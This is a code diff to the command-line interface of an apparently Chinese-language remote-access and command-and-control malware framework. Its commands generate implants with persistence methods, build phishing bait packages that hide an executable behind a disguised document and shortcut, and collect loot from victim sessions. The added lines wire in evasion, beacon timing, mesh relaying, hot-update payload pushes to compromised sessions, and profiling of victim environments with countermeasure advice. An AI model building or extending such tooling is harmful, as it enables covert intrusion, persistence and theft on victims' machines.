@@ -3,6 +3,7 @@
 from .cli_common import *  # noqa: F401,F403
 from .cli_common import _mask_secret  # noqa: F401
 from .cli_commands import (cmd_gen, cmd_bait, delivery_kinds, cmd_deliver, cmd_packs, cmd_extend, cmd_sessions, cmd_task, _wait_task, cmd_result, ApiBridge, _mk_server, _require_session, cmd_pull, cmd_push, cmd_grab, cmd_collect, cmd_loot, _human, cmd_watch, cmd_console)  # noqa: F401
+from .cli_extra import cmd_update, cmd_profile  # noqa: E402,F401
 
 
 def cmd_serve(args):
@@ -216,6 +217,12 @@ def main(argv=None):
     gp.add_argument("--persist-method", default=None,
                     help="持久化方式: auto/run/run_hklm/startup/schtask/service")
     gp.add_argument("--debug", action="store_true", help="植入体开启调试输出")
+    gp.add_argument("--endpoints", default="", help="F2 端点 JSON 数组")
+    gp.add_argument("--rhythm", default="", help="F3 节律策略 JSON 对象")
+    gp.add_argument("--mesh", default="", help="F6 mesh 配置 JSON 对象（可含 relay_port）")
+    gp.add_argument("--evasion", choices=["on", "off"], default=None)
+    gp.add_argument("--auto-ops", choices=["on", "off"], default=None)
+    gp.add_argument("--auto-ops-level", choices=["full", "safe", "adaptive"], default=None)
     gp.set_defaults(func=cmd_gen)
 
     bp = sub.add_parser("bait", help="一条命令产出成品投递包（文档伪装 + 隐藏 exe + 快捷方式）")
@@ -278,6 +285,18 @@ def main(argv=None):
 
     lp = sub.add_parser("sessions", help="列出会话")
     lp.set_defaults(func=cmd_sessions)
+
+    up2 = sub.add_parser("update", help="F1 给会话下发热更新并等待完成")
+    up2.add_argument("session")
+    up2.add_argument("payload", help="服务端 payloads 目录中的文件名")
+    up2.add_argument("--url-base", default="", help="下载根地址；inband 时可省略")
+    up2.add_argument("--inband", action="store_true", help="走当前 C2 通道 update_chunk")
+    up2.add_argument("-t", "--timeout", type=int, default=90)
+    up2.set_defaults(func=cmd_update)
+
+    pf2 = sub.add_parser("profile", help="F7 查询会话环境画像与对抗建议")
+    pf2.add_argument("session")
+    pf2.set_defaults(func=cmd_profile)
 
     pp = sub.add_parser("packs", help="列出可下发的运行时能力包")
     pp.set_defaults(func=cmd_packs)
